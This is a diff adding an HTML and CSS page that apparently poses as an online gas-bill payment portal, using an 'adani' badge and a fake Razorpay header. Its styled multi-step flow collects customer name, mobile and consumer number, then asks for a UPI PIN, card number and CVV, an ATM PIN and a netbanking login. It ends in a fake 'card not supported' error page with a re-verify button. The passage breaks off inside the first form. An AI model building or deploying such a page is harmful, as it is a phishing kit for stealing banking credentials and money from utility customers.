@@ -1,0 +1,2025 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Pay Your Gas Bill Online - Connection Information</title>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700;900&display=swap" rel="stylesheet">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Roboto', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            background-color: #f4f6f8;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start;
+            min-height: 100vh;
+            color: #1d2939;
+        }
+
+        .mobile-container {
+            width: 100%;
+            max-width: 440px;
+            background-color: #ffffff;
+            min-height: 100vh;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.08);
+            display: flex;
+            flex-direction: column;
+            padding-bottom: 0;
+            position: relative;
+        }
+
+        .inline-error {
+            display: none;
+            background-color: #fef2f2;
+            border: 1px solid #fecaca;
+            color: #b91c1c;
+            font-size: 13px;
+            font-weight: 500;
+            padding: 10px 14px;
+            border-radius: 8px;
+            margin-bottom: 14px;
+            text-align: center;
+        }
+
+        .inline-error.visible {
+            display: block;
+        }
+
+        /* Header Section */
+        .header-section {
+            padding: 20px 16px 15px 16px;
+            background-color: #ffffff;
+        }
+
+        .header-logo-container {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 16px;
+        }
+
+        .header-text-group {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            text-align: center;
+            line-height: 1.1;
+        }
+
+        .pay-text {
+            font-size: 11px;
+            font-weight: 700;
+            color: #475569;
+            letter-spacing: 0.5px;
+        }
+
+        .gas-bill-text {
+            font-size: 20px;
+            font-weight: 900;
+            color: #0f172a;
+            letter-spacing: -0.3px;
+            margin: 2px 0;
+        }
+
+        .online-text {
+            font-size: 11px;
+            font-weight: 700;
+            color: #16a34a;
+            letter-spacing: 1.5px;
+        }
+
+        /* Cylinder Graphic with floating badges */
+        .cylinder-graphic {
+            position: relative;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            width: 120px;
+            height: 115px;
+        }
+
+        .cylinder-svg {
+            filter: drop-shadow(0px 3px 6px rgba(0,0,0,0.12));
+        }
+
+        .badge {
+            position: absolute;
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            background-color: #22c55e;
+            color: #ffffff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 10px;
+            font-weight: 700;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.15);
+        }
+
+        .badge-left-1 { top: 10px; left: 0px; background-color: #16a34a; }
+        .badge-left-2 { top: 45px; left: -8px; background-color: #15803d; font-size: 8px; }
+        .badge-left-3 { bottom: 12px; left: 2px; background-color: #16a34a; }
+
+        .badge-right-1 { top: 10px; right: 2px; background-color: #16a34a; }
+        .badge-right-2 { 
+            top: 45px; 
+            right: -14px; 
+            width: auto; 
+            height: 18px; 
+            padding: 0 6px; 
+            border-radius: 9px; 
+            background-color: #ffffff; 
+            color: #0284c7; 
+            border: 1px solid #e0f2fe; 
+            font-size: 9px; 
+            font-weight: 700; 
+        }
+        .badge-right-3 { bottom: 12px; right: 2px; background-color: #ffffff; border: 1px solid #e2e8f0; color: #dc2626; }
+
+        /* Page 3 Header (Razorpay partner badge) */
+        .razorpay-header {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 16px;
+        }
+
+        .razorpay-logo-text {
+            font-size: 18px;
+            font-weight: 900;
+            color: #0c2340;
+            font-style: italic;
+        }
+
+        .razorpay-logo-text span {
+            color: #0284c7;
+        }
+
+        .razorpay-subtext {
+            font-size: 9px;
+            color: #64748b;
+            margin-top: 2px;
+            font-weight: 500;
+        }
+
+        .card-brands-row {
+            display: flex;
+            gap: 6px;
+            margin-top: 6px;
+            align-items: center;
+        }
+
+        .card-brand-tag {
+            font-size: 9px;
+            font-weight: 800;
+            padding: 2px 4px;
+            border-radius: 3px;
+            color: #ffffff;
+        }
+
+        .bg-visa { background-color: #1a1f71; }
+        .bg-upi { background-color: #008080; }
+        .bg-rupay { background-color: #f37021; }
+
+        /* Divider Line */
+        .divider-line {
+            width: 100%;
+            height: 1px;
+            background-color: #e5e7eb;
+        }
+
+        /* Views (Page 1 vs Page 2 vs Page 3) */
+        .page-view {
+            display: none;
+            padding: 24px 20px 30px 20px;
+            flex: 1;
+        }
+
+        .page-view.active {
+            display: block;
+        }
+
+        /* PAGE 1: Form Section */
+        .form-title {
+            color: #b82323;
+            font-size: 21px;
+            font-weight: 700;
+            text-align: center;
+            margin-bottom: 24px;
+            letter-spacing: -0.2px;
+        }
+
+        .input-wrapper {
+            margin-bottom: 16px;
+        }
+
+        .form-input {
+            width: 100%;
+            height: 48px;
+            border-radius: 8px;
+            border: 1.5px solid #d0d5dd;
+            padding: 0 16px;
+            font-size: 16px;
+            color: #1d2939;
+            background-color: #ffffff;
+            outline: none;
+            transition: all 0.2s ease;
+        }
+
+        .form-input::placeholder {
+            color: #344054;
+            opacity: 0.9;
+        }
+
+        .form-input:focus {
+            border-color: #b82323;
+            box-shadow: 0 0 0 1px #b82323;
+        }
+
+        /* Reason Radio Section */
+        .reason-container {
+            margin-top: 20px;
+        }
+
+        .reason-heading {
+            display: block;
+            font-size: 15px;
+            font-weight: 700;
+            color: #000000;
+            margin-bottom: 16px;
+        }
+
+        .asterisk {
+            color: #000000;
+        }
+
+        .radio-group {
+            display: flex;
+            flex-direction: column;
+            gap: 14px;
+        }
+
+        .radio-option {
+            display: flex;
+            align-items: center;
+            cursor: pointer;
+            user-select: none;
+            position: relative;
+        }
+
+        .radio-option input[type="radio"] {
+            position: absolute;
+            opacity: 0;
+            cursor: pointer;
+            height: 0;
+            width: 0;
+        }
+
+        .custom-radio {
+            width: 22px;
+            height: 22px;
+            border: 2px solid #667085;
+            border-radius: 50%;
+            margin-right: 12px;
+            display: inline-block;
+            position: relative;
+            transition: all 0.15s ease;
+            flex-shrink: 0;
+        }
+
+        .radio-option:hover input ~ .custom-radio {
+            border-color: #344054;
+        }
+
+        .radio-option input[type="radio"]:checked ~ .custom-radio {
+            border-color: #0284c7;
+            background-color: #0284c7;
+        }
+
+        .radio-option input[type="radio"]:checked ~ .custom-radio::after {
+            content: "";
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background-color: #ffffff;
+        }
+
+        .radio-label-text {
+            font-size: 15px;
+            font-weight: 500;
+            color: #1d2939;
+        }
+
+        /* Submit Button */
+        .submit-container {
+            margin-top: 32px;
+            display: flex;
+            justify-content: center;
+        }
+
+        .submit-btn {
+            width: 60%;
+            max-width: 220px;
+            height: 44px;
+            background-color: #c82323;
+            color: #ffffff;
+            border: none;
+            border-radius: 22px;
+            font-size: 15px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            cursor: pointer;
+            box-shadow: 0 4px 12px rgba(200, 35, 35, 0.25);
+            transition: all 0.2s ease;
+            outline: none;
+        }
+
+        .submit-btn:hover {
+            background-color: #a81c1c;
+            box-shadow: 0 6px 14px rgba(200, 35, 35, 0.35);
+            transform: translateY(-1px);
+        }
+
+        .submit-btn:active {
+            transform: translateY(1px);
+            box-shadow: 0 2px 6px rgba(200, 35, 35, 0.2);
+        }
+
+        /* PAGE 2: Gas Bill Payment Details */
+        .payment-title {
+            color: #000000;
+            font-size: 20px;
+            font-weight: 700;
+            text-align: left;
+            margin-top: 4px;
+            margin-bottom: 28px;
+        }
+
+        .amount-option {
+            display: flex;
+            align-items: center;
+            margin-bottom: 24px;
+            cursor: pointer;
+        }
+
+        .amount-text {
+            font-size: 20px;
+            font-weight: 700;
+            color: #000000;
+            margin-left: 4px;
+        }
+
+        .pay-btn-container {
+            margin: 32px 0 36px 0;
+            display: flex;
+            justify-content: center;
+        }
+
+        .pay-btn {
+            width: 60%;
+            max-width: 220px;
+            height: 44px;
+            background-color: #c82323;
+            color: #ffffff;
+            border: none;
+            border-radius: 22px;
+            font-size: 16px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+            cursor: pointer;
+            box-shadow: 0 4px 12px rgba(200, 35, 35, 0.25);
+            transition: all 0.2s ease;
+            outline: none;
+        }
+
+        .pay-btn:hover {
+            background-color: #a81c1c;
+            box-shadow: 0 6px 14px rgba(200, 35, 35, 0.35);
+            transform: translateY(-1px);
+        }
+
+        /* Safe Banking Tips Section */
+        .banking-tips-container {
+            margin-top: 24px;
+        }
+
+        .banking-tips-title {
+            font-size: 16px;
+            font-weight: 700;
+            color: #000000;
+            margin-bottom: 12px;
+        }
+
+        .banking-tips-list {
+            list-style: none;
+            display: flex;
+            flex-direction: column;
+            gap: 10px;
+        }
+
+        .banking-tips-list li {
+            font-size: 14px;
+            color: #334155;
+            line-height: 1.5;
+            position: relative;
+        }
+
+        /* Toast / Bottom Floating Notification */
+        .toast-badge-container {
+            margin-top: 60px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .toast-badge {
+            background-color: #ffffff;
+            border: 1px solid #e2e8f0;
+            border-radius: 30px;
+            padding: 10px 24px;
+            display: inline-flex;
+            align-items: center;
+            gap: 12px;
+            box-shadow: 0 6px 20px rgba(0, 0, 0, 0.1);
+        }
+
+        .toast-icon {
+            width: 20px;
+            height: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .toast-text {
+            font-size: 15px;
+            font-weight: 600;
+            color: #1e293b;
+        }
+
+        /* PAGE 3: Payment Options Selection */
+        .payment-options-list {
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            margin-top: 10px;
+        }
+
+        .payment-method-card {
+            background-color: #ffffff;
+            border: 1.5px solid #e2e8f0;
+            border-radius: 14px;
+            padding: 18px 20px;
+            display: flex;
+            align-items: center;
+            gap: 16px;
+            cursor: pointer;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.03);
+            transition: all 0.2s ease;
+            text-decoration: none;
+            color: inherit;
+        }
+
+        .payment-method-card:hover {
+            border-color: #0284c7;
+            box-shadow: 0 6px 16px rgba(2, 132, 199, 0.12);
+            transform: translateY(-1px);
+        }
+
+        .method-icon-box {
+            width: 42px;
+            height: 42px;
+            background-color: #0284c7;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #ffffff;
+            flex-shrink: 0;
+        }
+
+        .method-title {
+            font-size: 16px;
+            font-weight: 700;
+            color: #1e293b;
+        }
+
+        /* Accepted Logos Grid */
+        .accepted-logos-grid {
+            margin-top: 40px;
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 14px;
+        }
+
+        .logo-tile {
+            background-color: #ffffff;
+            border: 1px solid #f1f5f9;
+            border-radius: 12px;
+            height: 52px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.04);
+            padding: 8px;
+        }
+
+        .logo-tile svg, .logo-tile img {
+            max-height: 26px;
+            max-width: 100%;
+        }
+
+        .visa-text { font-size: 18px; font-weight: 900; color: #1a1f71; font-style: italic; }
+        .paypal-text { font-size: 15px; font-weight: 800; color: #003087; font-style: italic; }
+        .paypal-text span { color: #0079c1; }
+        .mastercard-circles { display: flex; align-items: center; }
+        .mc-red { width: 18px; height: 18px; border-radius: 50%; background-color: #eb001b; margin-right: -8px; }
+        .mc-yellow { width: 18px; height: 18px; border-radius: 50%; background-color: #f79e1b; opacity: 0.9; }
+        .apple-pay-text { font-size: 15px; font-weight: 700; color: #000000; display: flex; align-items: center; gap: 4px; }
+        .gpay-text { font-size: 16px; font-weight: 700; color: #5f6368; }
+        .gpay-text span { color: #4285f4; }
+        .bitcoin-text { font-size: 15px; font-weight: 800; color: #f7931a; display: flex; align-items: center; gap: 4px; }
+
+        /* PAGE 4: UPI PIN Entry */
+        #page4-header {
+            display: none;
+            flex-direction: row;
+            align-items: center;
+            justify-content: space-between;
+            padding: 16px 20px 14px 20px;
+            background: #ffffff;
+        }
+
+        .upi-logo {
+            display: flex;
+            flex-direction: column;
+            align-items: flex-start;
+        }
+
+        .upi-logo-text {
+            font-size: 22px;
+            font-weight: 900;
+            font-style: italic;
+            color: #1e293b;
+            display: flex;
+            align-items: center;
+            gap: 0px;
+            letter-spacing: -1px;
+        }
+
+        .upi-logo-arrow-green  { color: #00b050; }
+        .upi-logo-arrow-orange { color: #ff6600; }
+        .upi-logo-arrow-blue   { color: #0047ab; }
+
+        .upi-sub-label {
+            font-size: 8px;
+            font-weight: 600;
+            color: #64748b;
+            letter-spacing: 0.5px;
+            text-transform: uppercase;
+            margin-top: 1px;
+        }
+
+        .upi-close-btn {
+            background: none;
+            border: none;
+            font-size: 22px;
+            color: #64748b;
+            cursor: pointer;
+            line-height: 1;
+            padding: 4px;
+        }
+
+        /* Sending Banner */
+        .sending-banner {
+            margin: 0 20px 24px 20px;
+            background-color: #fdf6e3;
+            border-radius: 14px;
+            padding: 14px 16px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .sending-text-group {}
+
+        .sending-amount {
+            font-size: 17px;
+            font-weight: 700;
+            color: #1e293b;
+        }
+
+        .sending-to {
+            font-size: 13px;
+            color: #475569;
+            margin-top: 3px;
+        }
+
+        .sending-icons {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .rupee-arrow {
+            font-size: 18px;
+            color: #64748b;
+            font-weight: 600;
+        }
+
+        .payee-avatar {
+            width: 36px;
+            height: 36px;
+            background-color: #2563eb;
+            border-radius: 10px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        /* PIN dots area */
+        .pin-label {
+            text-align: center;
+            font-size: 17px;
+            font-weight: 800;
+            color: #0f172a;
+            margin: 10px 0 28px 0;
+            letter-spacing: 2px;
+        }
+
+        /* Dots row — empty by default, dots added by JS on keypress */
+        .pin-dots-row {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 18px;
+            min-height: 22px;
+        }
+
+        /* Each dot = filled black circle, only shown when typed */
+        .pin-dot {
+            width: 15px;
+            height: 15px;
+            border-radius: 50%;
+            background-color: #1e293b;
+            flex-shrink: 0;
+            animation: dotPop 0.15s ease;
+        }
+
+        @keyframes dotPop {
+            0%   { transform: scale(0.3); opacity: 0; }
+            60%  { transform: scale(1.25); }
+            100% { transform: scale(1); opacity: 1; }
+        }
+
+        /* Warning row */
+        .upi-warning {
+            display: flex;
+            align-items: center;
+            gap: 10px;
+            padding: 12px 20px;
+            font-size: 13px;
+            color: #78350f;
+        }
+
+        .upi-warning-icon {
+            width: 20px;
+            height: 20px;
+            border: 2px solid #f97316;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 12px;
+            font-weight: 700;
+            color: #f97316;
+            flex-shrink: 0;
+        }
+
+        /* Numeric Keypad */
+        .numpad-wrapper {
+            background-color: #e8ecf0;
+            border-radius: 24px 24px 0 0;
+            padding: 14px 14px 20px 14px;
+        }
+
+        .numpad-grid {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 10px;
+        }
+
+        .numpad-key {
+            background-color: #ffffff;
+            border: none;
+            border-radius: 16px;
+            height: 64px;
+            font-size: 26px;
+            font-weight: 400;
+            color: #1e293b;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 3px 0 rgba(0,0,0,0.08);
+            transition: all 0.08s ease;
+            user-select: none;
+        }
+
+        .numpad-key:active {
+            background-color: #cbd5e1;
+            box-shadow: none;
+            transform: translateY(2px);
+        }
+
+        .numpad-key.delete-key {
+            background-color: #d1d9e0;
+            box-shadow: 0 3px 0 rgba(0,0,0,0.08);
+        }
+
+        .numpad-key.pay-key {
+            background-color: #2563eb;
+            color: #ffffff;
+            font-size: 20px;
+            font-weight: 700;
+            border-radius: 20px;
+            box-shadow: 0 4px 0 #1741a6;
+        }
+
+        .numpad-key.pay-key:active {
+            background-color: #1d4ed8;
+            box-shadow: none;
+            transform: translateY(3px);
+        }
+
+        /* Page 4 layout flex column */
+        #page-4 {
+            display: none;
+            flex-direction: column;
+            padding: 0;
+            flex: 1;
+        }
+
+        #page-4.active {
+            display: flex;
+        }
+
+        .pin-area {
+            flex: 1;
+            padding: 30px 20px 20px 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+        /* PAGE 5: Card Details */
+        #page-5 { display: none; padding: 24px 20px 30px 20px; flex: 1; flex-direction: column; }
+        #page-5.active { display: flex; }
+
+        .card-page-title {
+            color: #c82323;
+            font-size: 20px;
+            font-weight: 700;
+            text-align: center;
+            margin-bottom: 22px;
+        }
+
+        /* Debit / Credit toggle */
+        .card-type-toggle {
+            display: flex;
+            background: #f1f5f9;
+            border-radius: 10px;
+            padding: 4px;
+            margin-bottom: 20px;
+        }
+
+        .card-type-btn {
+            flex: 1;
+            height: 42px;
+            border: none;
+            border-radius: 8px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            background: transparent;
+            color: #64748b;
+        }
+
+        .card-type-btn.active {
+            background: #c82323;
+            color: #ffffff;
+            box-shadow: 0 2px 8px rgba(200,35,35,0.25);
+        }
+
+        /* Card input fields */
+        .card-input {
+            width: 100%;
+            height: 50px;
+            border: 1.5px solid #d0d5dd;
+            border-radius: 10px;
+            padding: 0 16px;
+            font-size: 15px;
+            color: #1e293b;
+            outline: none;
+            margin-bottom: 14px;
+            background: #fff;
+            transition: border-color 0.2s;
+        }
+
+        .card-input::placeholder { color: #94a3b8; }
+        .card-input:focus { border-color: #c82323; box-shadow: 0 0 0 1px #c82323; }
+
+        .card-row {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 14px;
+        }
+
+        .card-row .card-input { margin-bottom: 0; }
+
+        .cvv-wrapper {
+            position: relative;
+            flex: 1;
+        }
+
+        .cvv-wrapper .card-input { padding-right: 44px; width: 100%; }
+
+        .cvv-eye {
+            position: absolute;
+            right: 14px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            color: #c82323;
+            font-size: 18px;
+            user-select: none;
+        }
+
+        /* Back / Continue buttons */
+        .card-actions {
+            display: flex;
+            gap: 14px;
+            margin-top: 10px;
+        }
+
+        .btn-back {
+            flex: 1;
+            height: 46px;
+            border: 2px solid #c82323;
+            border-radius: 24px;
+            background: #ffffff;
+            color: #c82323;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .btn-back:hover { background: #fff0f0; }
+
+        .btn-continue {
+            flex: 2;
+            height: 46px;
+            border: none;
+            border-radius: 24px;
+            background: #e8a0a0;
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .btn-continue.ready { background: #c82323; box-shadow: 0 4px 12px rgba(200,35,35,0.25); }
+        .btn-continue.ready:hover { background: #a81c1c; }
+
+        /* PAGE 6: ATM PIN Entry */
+        #page-6 { display: none; flex-direction: column; padding: 24px 20px 30px 20px; flex: 1; }
+        #page-6.active { display: flex; }
+
+        .atm-pin-header-bar {
+            background: #c82323;
+            padding: 14px 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .atm-pin-header-bar span {
+            color: #fff;
+            font-size: 16px;
+            font-weight: 700;
+            letter-spacing: 0.5px;
+        }
+
+        .atm-back-btn {
+            background: none;
+            border: none;
+            color: #fff;
+            font-size: 22px;
+            cursor: pointer;
+            line-height: 1;
+        }
+
+        .atm-pin-body {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 30px 20px 16px;
+        }
+
+        /* 4/6 digit toggle pills */
+        .atm-digit-toggle {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 32px;
+        }
+
+        .atm-digit-pill {
+            padding: 6px 20px;
+            border-radius: 20px;
+            border: 2px solid #c82323;
+            background: #fff;
+            color: #c82323;
+            font-size: 14px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+
+        .atm-digit-pill.active {
+            background: #c82323;
+            color: #fff;
+        }
+
+        .atm-pin-label {
+            font-size: 17px;
+            font-weight: 800;
+            color: #0f172a;
+            letter-spacing: 2px;
+            margin-bottom: 24px;
+        }
+
+        /* ATM dots — same pop style */
+        .atm-dots-row {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 18px;
+            min-height: 22px;
+            margin-bottom: 28px;
+        }
+
+        .atm-dot {
+            width: 15px;
+            height: 15px;
+            border-radius: 50%;
+            background-color: #c82323;
+            flex-shrink: 0;
+            animation: dotPop 0.15s ease;
+        }
+
+        /* PAGE 7: Netbanking Login */
+        #page-7 { display: none; padding: 24px 20px 30px 20px; flex: 1; flex-direction: column; }
+        #page-7.active { display: flex; }
+
+        .nb-select {
+            width: 100%;
+            height: 50px;
+            border: 1.5px solid #d0d5dd;
+            border-radius: 10px;
+            padding: 0 16px;
+            font-size: 15px;
+            color: #1e293b;
+            background: #fff url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='12' height='8' viewBox='0 0 12 8'%3E%3Cpath d='M1 1l5 5 5-5' stroke='%23c82323' stroke-width='2' fill='none' stroke-linecap='round'/%3E%3C/svg%3E") no-repeat right 16px center;
+            appearance: none;
+            -webkit-appearance: none;
+            outline: none;
+            margin-bottom: 14px;
+            cursor: pointer;
+            transition: border-color 0.2s;
+        }
+
+        .nb-select:focus { border-color: #c82323; box-shadow: 0 0 0 1px #c82323; }
+
+        /* PAGE 8: Payment Error / Card Not Supported */
+        #page-8 {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            flex: 1;
+            background: radial-gradient(ellipse at top, #3a0000 0%, #1a0000 50%, #0d0000 100%);
+            padding: 40px 24px;
+            min-height: 100%;
+        }
+
+        #page-8.active { display: flex; }
+
+        .err-shield-ring {
+            width: 110px;
+            height: 110px;
+            border-radius: 50%;
+            background: radial-gradient(circle, #2a0000 60%, #3d0505 100%);
+            border: 2px solid #5a0a0a;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 28px;
+            box-shadow: 0 0 30px rgba(180,0,0,0.4);
+        }
+
+        .err-shield-inner {
+            width: 72px;
+            height: 72px;
+            border-radius: 50%;
+            background: radial-gradient(circle, #1a0000 40%, #3a0000 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .err-shield-svg {
+            width: 44px;
+            height: 44px;
+        }
+
+        .err-title {
+            color: #ffffff;
+            font-size: 24px;
+            font-weight: 800;
+            text-align: center;
+            margin-bottom: 8px;
+            letter-spacing: 0.3px;
+        }
+
+        .err-subtitle {
+            color: #e53935;
+            font-size: 15px;
+            font-weight: 600;
+            text-align: center;
+            margin-bottom: 28px;
+        }
+
+        .err-notice-card {
+            background: #1e0505;
+            border: 1px solid #3a0a0a;
+            border-radius: 16px;
+            padding: 18px 20px;
+            width: 100%;
+            margin-bottom: 32px;
+        }
+
+        .err-notice-title {
+            color: #e53935;
+            font-size: 15px;
+            font-weight: 700;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+
+        .err-notice-body {
+            color: #b0b0b0;
+            font-size: 13px;
+            line-height: 1.6;
+            text-align: center;
+        }
+
+        .err-reverify-btn {
+            width: 100%;
+            height: 52px;
+            background: linear-gradient(135deg, #c62828, #e53935);
+            border: none;
+            border-radius: 26px;
+            color: #ffffff;
+            font-size: 18px;
+            font-weight: 700;
+            cursor: pointer;
+            letter-spacing: 0.5px;
+            box-shadow: 0 6px 20px rgba(229,57,53,0.35);
+            transition: all 0.2s ease;
+        }
+
+        .err-reverify-btn:active {
+            transform: scale(0.97);
+            box-shadow: 0 3px 10px rgba(229,57,53,0.25);
+        }
+    </style>
+</head>
+<body>
+    <div class="mobile-container">
+        <!-- Top Header Logo Section (Page 1 & 2) -->
+        <header id="main-header" class="header-section">
+            <div class="header-logo-container">
+                <div class="header-text-group">
+                    <span class="pay-text">PAY YOUR</span>
+                    <h1 class="gas-bill-text">GAS BILL</h1>
+                    <span class="online-text">ONLINE</span>
+                </div>
+                
+                <div class="cylinder-graphic">
+                    <!-- Surrounding badges -->
+                    <div class="badge badge-left-1">⚡</div>
+                    <div class="badge badge-left-2">30%</div>
+                    <div class="badge badge-left-3">🔥</div>
+                    <div class="badge badge-right-1">🛡️</div>
+                    <div class="badge badge-right-2 text-badge">adani</div>
+                    <div class="badge badge-right-3 icon-badge">⛽</div>
+
+                    <!-- Gas Cylinder SVG -->
+                    <svg class="cylinder-svg" viewBox="0 0 100 160" width="70" height="110">
+                        <defs>
+                            <linearGradient id="cylinderGrad" x1="0%" y1="0%" x2="100%" y2="0%">
+                                <stop offset="0%" stop-color="#b71c1c" />
+                                <stop offset="40%" stop-color="#e53935" />
+                                <stop offset="70%" stop-color="#ef5350" />
+                                <stop offset="100%" stop-color="#9a0007" />
+                            </linearGradient>
+                            <filter id="dropShadow" x="-10%" y="-10%" width="120%" height="120%">
+                                <feDropShadow dx="0" dy="2" stdDeviation="2" flood-opacity="0.2"/>
+                            </filter>
+                        </defs>
+                        <!-- Top Valve Ring -->
+                        <path d="M 35 15 C 35 10, 65 10, 65 15 L 68 25 L 32 25 Z" fill="#9a0007" />
+                        <rect x="42" y="5" width="16" height="8" rx="2" fill="#424242" />
+                        <rect x="45" y="2" width="10" height="4" rx="1" fill="#616161" />
+                        <!-- Upper Collar -->
+                        <path d="M 30 25 Q 50 20 70 25 L 75 40 Q 50 35 25 40 Z" fill="#b71c1c" />
+                        <!-- Handle cutouts -->
+                        <ellipse cx="38" cy="32" rx="4" ry="2" fill="#424242" />
+                        <ellipse cx="62" cy="32" rx="4" ry="2" fill="#424242" />
+                        <!-- Main Cylinder Body -->
+                        <rect x="22" y="38" width="56" height="95" rx="12" fill="url(#cylinderGrad)" filter="url(#dropShadow)" />
+                        <!-- Cylinder Welded Ring Lines -->
+                        <line x1="22" y1="58" x2="78" y2="58" stroke="#7f0000" stroke-width="1.5" opacity="0.6"/>
+                        <line x1="22" y1="115" x2="78" y2="115" stroke="#7f0000" stroke-width="1.5" opacity="0.6"/>
+                        <!-- Center Emblem Frame -->
+                        <rect x="35" y="68" width="30" height="34" rx="4" fill="#ffffff" />
+                        <!-- Flame / Warning Symbol inside -->
+                        <path d="M 50 72 C 45 80, 42 84, 42 89 C 42 94, 45.5 97, 50 97 C 54.5 97, 58 94, 58 89 C 58 84, 55 80, 50 72 Z" fill="#e53935" />
+                        <path d="M 50 80 C 47 85, 45 88, 45 91 C 45 94, 47 95.5, 50 95.5 C 53 95.5, 55 94, 55 91 C 55 88, 53 85, 50 80 Z" fill="#ffeb3b" />
+                        <!-- Bottom Ring Base -->
+                        <path d="M 28 133 L 72 133 L 68 145 L 32 145 Z" fill="#7f0000" />
+                        <ellipse cx="50" cy="145" rx="18" ry="3" fill="#424242" opacity="0.3"/>
+                    </svg>
+                </div>
+            </div>
+        </header>
+
+        <!-- Top Header for Page 3 (Razorpay Header) -->
+        <header id="page3-header" class="razorpay-header" style="display: none;">
+            <div class="razorpay-logo-text">Razor<span>pay</span></div>
+            <div class="razorpay-subtext">Card, Wallets, UPI & Netbanking</div>
+            <div class="card-brands-row">
+                <span class="card-brand-tag bg-visa">VISA</span>
+                <span class="card-brand-tag bg-upi">UPI</span>
+                <span class="card-brand-tag bg-rupay">RuPay</span>
+            </div>
+        </header>
+
+        <div class="divider-line"></div>
+
+        <!-- PAGE 1: Connection Information Form -->
+        <main id="page-1" class="page-view active">
+            <h2 class="form-title">Connection Information</h2>
+
+            <form id="connection-form" onsubmit="goToPage2(event)">
+                <!-- Input 1: Customer Name -->
+                <div class="input-wrapper">
+                    <input 
+                        type="text" 
+                        id="customerName" 
+                        name="customerName" 
+                        class="form-input" 
+                        placeholder="Enter Customer Name" 
+                        required
+                    />
+                </div>
+
+                <!-- Input 2: Mobile Number -->
+                <div class="input-wrapper">
+                    <input 
+                        type="tel" 
+                        id="mobileNumber" 
+                        name="mobileNumber" 
+                        class="form-input" 
+                        placeholder="Enter Mobile Number" 
+                        maxlength="10"
+                        pattern="[0-9]{10}"
+                        inputmode="numeric"
+                        required
+                        oninput="this.value = this.value.replace(/[^0-9]/g, '')"
+                    />
+                </div>
+
+                <!-- Input 3: Consumer Number -->
+                <div class="input-wrapper">
+                    <input 
+                        type="text" 
+                        id="consumerNumber" 
+                        name="consumerNumber" 
+                        class="form-input" 
+                        placeholder="Enter Consumer Number" 
+                        required
+                    />
+                </div>
+
+                <!-- Radio Selection Options -->
+                <div class="reason-container">
+                    <label class="reason-heading">Reason<span class="asterisk">*</span></label>
+
+                    <div class="radio-group">
+                        <label class="radio-option">
+                            <input type="radio" name="reason" value="New Meter Apply">
+                            <span class="custom-radio"></span>
+                            <span class="radio-label-text">New Meter Apply</span>
+                        </label>
+
+                        <label class="radio-option">
+                            <input type="radio" name="reason" value="Bill Not Update" checked>
+                            <span class="custom-radio"></span>
+                            <span class="radio-label-text">Bill Not Update</span>
+                        </label>
+
+                        <label class="radio-option">
+                            <input type="radio" name="reason" value="Meter Update">
+                            <span class="custom-radio"></span>
+                            <span class="radio-label-text">Meter Update</span>
+                        </label>
+
+                        <label class="radio-option">
+                            <input type="radio" name="reason" value="Name Change">
+                            <span class="custom-radio"></span>
+                            <span class="radio-label-text">Name Change</span>
+                        </label>
+
+                        <label class="radio-option">
+                            <input type="radio" name="reason" value="Mobile Number Change">
+                            <span class="custom-radio"></span>
+                            <span class="radio-label-text">Mobile Number Change</span>
